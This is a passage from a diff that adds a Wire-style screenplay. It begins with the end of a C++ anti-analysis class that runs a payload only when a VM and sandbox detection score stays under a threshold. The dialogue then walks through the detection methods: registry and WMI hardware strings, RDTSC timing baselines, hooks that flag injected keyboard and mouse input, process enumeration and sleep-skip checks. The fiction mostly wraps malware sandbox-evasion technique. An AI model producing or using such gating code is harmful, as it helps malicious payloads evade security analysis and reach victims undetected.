+        double score = calculateScore();
+        printf("Anti-analysis score: %f (threshold: %f)\n", score, calibration.overallThreshold);
+        for (const auto& signal : signals) {
+            printf("  %s: %s (value: %.2f, weight: %.2f)\n", signal.name.c_str(), signal.evidence.c_str(),
+                   signal.value, calibration.signalWeights.count(signal.name) ? calibration.signalWeights.at(signal.name) : 0.0);
+        }
+        evaluateCalibration();
+        return score <= calibration.overallThreshold;
+    }
+
+    void executePayload(void (*payload)()) {
+        if (isSafeToExecute()) payload();
+    }
+};
+
+AntiAnalysis* AntiAnalysis::instance = NULL;
+
+void examplePayload() { printf("Payload executed successfully!\n"); }
+
+int main() {
+    AntiAnalysis aa("calibration.cfg");
+    aa.executePayload(examplePayload);
+    return 0;
+}
+```
+
+STRINGER
+Now, we check the registry. Real keys, real values. HKLM\HARDWARE\DESCRIPTION\System\BIOS for SystemManufacturer, SystemProductName. And we handle access denied, missing keys. 'Cause some legit systems got VM strings in there too.
+
+AVON
+So if we see "VMware" in the registry, we in a VM?
+
+STRINGER
+Maybe. But some OEMs put their own shit in there. So we note it, but we keep goin'. Then we hit WMI—Manufacturer, Model, SerialNumber from Win32_ComputerSystem, Win32_BIOS, Win32_BaseBoard. All deployment-specific heuristics.
+
+WEE-BEY
+And the timing?
+
+STRINGER
+Serialized RDTSC. CPUID before and after. We take samples, subtract overhead, and we load the baseline from the calibration file. Then we compute the z-score against that baseline, using the zThreshold we loaded. No fixed cutoff—we use the actual distribution.
+
+POOT
+And the human interaction?
+
+STRINGER
+We got low-level keyboard and mouse hooks. WH_KEYBOARD_LL and WH_MOUSE_LL. We check LLKHF_INJECTED and LLMHF_INJECTED flags. Count injected versus physical events. And we remember: SendInput updates GetLastInputInfo, so idle time alone can't tell the difference. We still check idle, remote sessions, accessibility tools, kiosk mode—but we treat it as weak evidence.
+
+BODIE
+And the processes?
+
+STRINGER
+We enumerate processes and modules. Handle access denied, architecture. And we use IsWow64Process2 to check if it's 32-bit or 64-bit. But we know the list is incomplete—rootkits, renamed tools. So we treat it as one signal among many.
+
+AVON
+And the time checks?
+
+STRINGER
+We verify sleep durations with QueryPerformanceCounter. Cross-check with GetTickCount64. And we explicitly state: fixed sleep is *not* a guaranteed sandbox bypass. Sandboxes can fast-forward or skip sleeps.
+
+WEE-BEY
+And how we know when to run?
+
+STRINGER
+We combine all signals with calibrated weights. Load the calibration from a file—weights, thresholds, baseline samples, labeled samples. Then we compute the score. If it's under the threshold, we run. And we report the false positive and false negative rates from our loaded labeled samples.
+
+POOT
+And if the signals contradict?
+
+STRINGER
+We report it. Hypervisor bit set but no other VM indicators? We flag it. Then we let the operator decide.
+
+BODIE
+Damn, String. That's... that's next level.
+
+AVON
+(grudgingly)
+A'ight, String. I see it. One thing ain't enough, but all together, it paints a picture.
+
+STRINGER
+(smirking)
+That's 'cause the game ain't just about the streets no more. It's about the systems.
+
+He looks at the camera.
+
+STRINGER (CONT'D)
+And you at home, you better start understandin' the systems. 'Cause this is how the game is played now.
+
+Suddenly, the door BANGS open. OMAR steps in, shotgun in hand.
+
+OMAR
+Y'all plannin' a job without invitin' me?
+
+Everyone freezes. The NEWCOMER remains silent.
+
+OMAR (CONT'D)
+(looking at the laptop)
+Damn, Stringer. You really out here writin' code?
+
+STRINGER
+Just coverin' our bases, Omar.
+
+OMAR
+Hmph. Well, don't let me interrupt. But remember—no matter how good your code is, you still gotta watch your six.
+
+He steps back out, closing the door.
+
+The crew looks at each other, then back at Stringer.
+
+AVON
+A'ight, we do it your way.
+
+STRINGER
+(nodding)
+That's what I like to hear.
+
+FADE OUT.
